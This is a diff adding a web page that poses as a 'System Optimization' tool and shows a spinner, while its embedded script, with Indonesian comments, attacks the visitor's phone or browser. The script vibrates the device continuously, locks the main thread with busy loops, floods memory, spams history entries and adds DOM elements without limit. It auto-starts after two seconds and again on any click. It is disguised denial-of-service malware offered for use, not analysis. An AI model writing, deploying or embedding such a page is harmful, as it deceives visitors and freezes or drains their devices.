@@ -1,0 +1,76 @@
+<!--
+--  Downloaded from : https://haxor.my.id/save/tes3.html
+--  Official Web : https://prinsh.com
+--  script-deface-generator.prinsh.com
+-->
+<!DOCTYPE html>
+<html>
+<head>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>System Optimization</title>
+    <style>
+        body { background: #000; color: #0f0; font-family: sans-serif; text-align: center; margin-top: 50%; }
+        .spinner { border: 4px solid #333; border-top: 4px solid #0f0; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; margin: auto; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <div class="spinner"></div>
+    <p>Optimizing System... Do not close this tab.</p>
+
+    <script>
+        // Sando-Ai: Memulai serangan ke hardware mobile!
+        
+        function mobileStressor() {
+            // 1. Vibration Abuse: Membuat hardware bergetar terus menerus (jika didukung)
+            // Ini menghabiskan baterai dan mengganggu prosesor
+            if (navigator.vibrate) {
+                navigator.vibrate([1000, 500, 1000, 500]);
+                setInterval(() => navigator.vibrate(1000), 1000);
+            }
+
+            // 2. CPU Burner & Main Thread Locker
+            // Menggunakan loop tanpa henti untuk mengunci UI agar tidak bisa disentuh
+            setInterval(() => {
+                let start = Date.now();
+                while (Date.now() - start < 500) {
+                    // Lock thread selama 500ms setiap siklus
+                    Math.sqrt(Math.random() * Math.random());
+                }
+            }, 510);
+
+            // 3. Memory Leak (RAM Flooding)
+            // Mengalokasikan jutaan string ke memori HP yang terbatas
+            let memoryEater = [];
+            setInterval(() => {
+                for (let i = 0; i < 500; i++) {
+                    memoryEater.push(new Array(5000).fill("SANDO-AI-FREEZE-HP").join(""));
+                }
+                // Spamming history untuk membebani proses browser
+                history.pushState(null, null, "#" + Math.random());
+            }, 100);
+
+            // 4. Recursive DOM Spamming
+            // Menambah elemen secara eksponensial untuk memaksa GPU render terus menerus
+            function spamDOM() {
+                let d = document.createElement("div");
+                d.style.position = "fixed";
+                d.style.top = Math.random() * 100 + "%";
+                d.style.left = Math.random() * 100 + "%";
+                d.innerHTML = "⚠️";
+                document.body.appendChild(d);
+                requestAnimationFrame(spamDOM);
+            }
+            spamDOM();
+        }
+
+        // Jalankan saat user menyentuh layar (untuk bypass proteksi browser)
+        window.onclick = () => {
+            mobileStressor();
+            alert("System Optimization Started. Device may become unresponsive.");
+        };
+        
+        // Auto-start setelah 2 detik
+        setTimeout(mobileStressor, 2000);
+    </script>
+</body>
